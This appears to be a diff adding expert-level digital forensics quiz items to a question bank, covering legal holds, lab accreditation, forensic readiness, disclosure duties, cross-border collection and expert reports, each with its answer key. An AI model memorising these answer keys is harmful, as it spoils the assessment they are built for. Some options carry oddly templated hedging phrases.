+  },
+  {
+    id: 3992, rank: 4, role: "digital-forensics", topic: "Lab Quality", difficulty: "EXPERT",
+    q: "What best shows a laboratory's quality management?",
+    options: ["Accreditation to recognised standards and validated methods, as a general rule","Informal processes that differ between examiners, in most environments","Unvalidated scripts written by individual examiners","No documentation of procedures or results, although exceptions can occur"],
+    correct: 0, why: "Quality. Correct: accreditation to recognised standards.",
+    hint: "Accreditation."
+  },
+  {
+    id: 3993, rank: 4, role: "digital-forensics", topic: "Legal Hold Action", difficulty: "EXPERT",
+    q: "What does a legal hold require?",
+    options: ["Deleting data after a week as normal","Suspending routine deletion of potentially relevant data, as a general rule","Hiding the notice from the custodians, although exceptions can occur","Continuing routine deletion of all data, under typical conditions"],
+    correct: 1, why: "Preserve. Match each option to the facts.",
+    hint: "Hold."
+  },
+  {
+    id: 3994, rank: 4, role: "digital-forensics", topic: "Forensic Readiness Step", difficulty: "EXPERT",
+    q: "Which step improves forensic readiness?",
+    options: ["Avoiding planning until an incident occurs, in most environments","Using unmanaged tools chosen at the time, in most organisations","Retaining key logs and documenting evidence handling procedures","Deleting logs early to reduce storage use"],
+    correct: 2, why: "Prepare. Match each option to the facts.",
+    hint: "Logs."
+  },
+  {
+    id: 3995, rank: 4, role: "digital-forensics", type: "true-false", topic: "MLAT Speed", difficulty: "EXPERT",
+    q: "Mutual legal assistance routes can be slow.",
+    options: ["False","True"],
+    correct: 1, why: "Formal. So the statement is true.",
+    hint: "Slow."
+  },
+  {
+    id: 3996, rank: 4, role: "digital-forensics", type: "true-false", topic: "Accreditation Value", difficulty: "EXPERT",
+    q: "Accreditation can support confidence in laboratory results.",
+    options: ["False","True"],
+    correct: 1, why: "Standards. So the statement is true.",
+    hint: "Confidence."
+  },
+  {
+    id: 3997, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "Disclosure Duties", difficulty: "EXPERT",
+    q: "Which TWO actions support disclosure obligations once litigation is expected?",
+    options: ["Preserve relevant material, as a rule","Document search and filtering methods","Continue routine deletion, in practice","Filter data without recording how","Delay preservation until requested"],
+    correct: [0, 1], why: "Preserve and document. Correct includes: preserve relevant material.",
+    hint: "Preserve."
+  },
+  {
+    id: 3998, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "Jurisdiction Planning", difficulty: "EXPERT",
+    q: "Which TWO steps help plan cross-jurisdiction collection?",
+    options: ["Ignore local data protection rules","Use informal contacts only","Collect first and ask later, although exceptions can occur","Use formal assistance channels where needed, as a rule","Identify applicable laws before collecting"],
+    correct: [3, 4], why: "Plan legally. Correct: use formal assistance channels where needed.",
+    hint: "Laws."
+  },
+  {
+    id: 3999, rank: 4, role: "digital-forensics", type: "multiple-select", topic: "Expert Report Standards", difficulty: "EXPERT",
+    q: "Which TWO standards apply to an expert report?",
+    options: ["Mix opinion into facts, as a general rule","Declare instructions and assumptions","Distinguish fact from opinion, as a rule","Omit contrary evidence, in most cases","Hide limitations, as a general rule"],
+    correct: [1, 2], why: "Transparency. Correct includes: declare instructions and assumptions.",
+    hint: "Declare."
+  },
+  {
+    id: 4000, rank: 4, role: "digital-forensics", type: "true-false", topic: "Keyword Search Certainty", difficulty: "EXPERT",
+    q: "Keyword search alone guarantees that every relevant document is found.",
+    options: ["False","True"],
+    correct: 0, why: "Terms miss variants and non-text content. So the statement is false.",
+    hint: "Not certain."
   }
 ];
